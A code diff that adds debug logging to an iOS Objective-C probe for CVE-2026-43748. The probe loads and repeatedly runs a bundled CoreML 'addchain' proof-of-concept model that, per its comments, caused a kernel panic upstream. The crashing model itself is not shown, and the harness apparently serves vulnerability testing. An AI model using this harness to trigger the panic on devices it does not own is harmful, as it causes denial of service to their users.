@@ -3452,6 +3452,7 @@ static void ane_coreml_probe(void)
 {
     printf("[i] ane: CVE-2026-43748 CoreML addchain probe start\n");
     sum_line("ane: coreml probe start");
+    printf("[i] ane: step=bundle resources=%s\n", [NSBundle mainBundle].resourcePath.UTF8String);
 
     NSBundle *b = [NSBundle mainBundle];
     MLModel *model = nil;
@@ -3461,11 +3462,15 @@ static void ane_coreml_probe(void)
     // (same bundle the PoC ships). iOS 18 loads espresso-format models
     // fine; this is the exact artifact that produced the panic upstream.
     NSURL *model_url = [b URLForResource:@"XVRC27_254in_1out_addchain" withExtension:@"mlmodelc"];
+    printf("[i] ane: step=mlmodelc-lookup url=%s\n",
+           model_url ? model_url.path.UTF8String : "<nil>");
     if (model_url) {
-        printf("[i] ane: bundled mlmodelc url=%s\n", model_url.path.UTF8String);
+        printf("[i] ane: step=mlmodelc-load-begin\n");
         MLModelConfiguration *cfgA = [MLModelConfiguration new];
         cfgA.computeUnits = MLComputeUnitsAll;
         model = [MLModel modelWithContentsOfURL:model_url configuration:cfgA error:&err];
+        printf("[i] ane: step=mlmodelc-load-done model=%p err=%s\n", model,
+               err ? err.description.UTF8String : "<nil>");
         if (model) printf("[i] ane: bundled mlmodelc loaded\n");
         else printf("[i] ane: bundled mlmodelc load failed: %s\n",
                     err.description.UTF8String);
@@ -3484,14 +3489,24 @@ static void ane_coreml_probe(void)
             if ([[NSFileManager defaultManager] copyItemAtURL:raw toURL:spec error:nil] ||
                 [[NSFileManager defaultManager] fileExistsAtPath:spec.path]) {
                 err = nil;
+                printf("[i] ane: step=compile-begin spec=%s\n", spec.path.UTF8String);
                 NSURL *compiled = [MLModel compileModelAtURL:spec error:&err];
+                printf("[i] ane: step=compile-done compiled=%s err=%s\n",
+                       compiled ? compiled.path.UTF8String : "<nil>",
+                       err ? err.description.UTF8String : "<nil>");
                 printf("[i] ane: on-device compile -> %s err=%s\n",
-                       compiled.path.UTF8String, err ? err.description.UTF8String : "<nil>");
+                       compiled ? compiled.path.UTF8String : "<nil>",
+                       err ? err.description.UTF8String : "<nil>");
                 if (compiled) {
+                    printf("[i] ane: step=model-load-begin\n");
                     MLModelConfiguration *cfg0 = [MLModelConfiguration new];
                     cfg0.computeUnits = MLComputeUnitsAll;
                     model = [MLModel modelWithContentsOfURL:compiled configuration:cfg0 error:&err];
+                    printf("[i] ane: step=model-load-done model=%p err=%s\n", model,
+                           err ? err.description.UTF8String : "<nil>");
                 }
+            } else {
+                printf("[i] ane: step=spec-copy-failed\n");
             }
         }
     }
@@ -3508,6 +3523,7 @@ static void ane_coreml_probe(void)
     }
     printf("[i] ane: MLModel loaded, building 254 inputs\n");
 
+    printf("[i] ane: step=inputs-begin n=254\n");
     NSMutableDictionary<NSString *, MLFeatureValue *> *features =
         [NSMutableDictionary dictionaryWithCapacity:254];
     double expected = 0.0;
@@ -3528,6 +3544,7 @@ static void ane_coreml_probe(void)
             [MLFeatureValue featureValueWithMultiArray:a];
     }
 
+    printf("[i] ane: step=provider-begin\n");
     MLDictionaryFeatureProvider *provider =
         [[MLDictionaryFeatureProvider alloc] initWithDictionary:features error:&err];
     if (!provider) {
@@ -3535,10 +3552,15 @@ static void ane_coreml_probe(void)
         sum_line("ane: provider failed");
         return;
     }
+    printf("[i] ane: step=predict-loop-begin iters=300\n");
 
     for (uint32_t it = 0; it < 300; it++) {
+        if (it < 8 || (it % 25) == 0)
+            printf("[i] ane: step=predict-call it=%u\n", it);
         NSError *perr = nil;
         id<MLFeatureProvider> pred = [model predictionFromFeatures:provider error:&perr];
+        printf("[i] ane: step=predict-return it=%u pred=%p err=%s\n", it, pred,
+               perr ? perr.description.UTF8String : "<nil>");
         if (!pred) {
             printf("[i] ane: predict it=%u failed: %s\n", it,
                    perr.description.UTF8String);
@@ -3552,6 +3574,7 @@ static void ane_coreml_probe(void)
                    out ? [out[0] doubleValue] : -1.0, expected);
         usleep(25000);
     }
+    printf("[i] ane: step=loop-done\n");
     printf("[i] ane: coreml loop done\n");
     sum_line("ane: coreml probe done - kernel alive");
 }
